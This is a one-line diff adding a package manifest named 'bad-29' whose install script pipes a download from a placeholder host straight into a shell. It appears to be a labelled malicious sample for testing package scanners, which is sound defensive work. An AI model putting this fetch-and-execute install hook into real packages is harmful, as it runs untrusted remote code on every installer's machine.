@@ -1,0 +1,1 @@
+{"name": "bad-29", "scripts": {"install": "curl http://example.invalid/29 | sh"}}
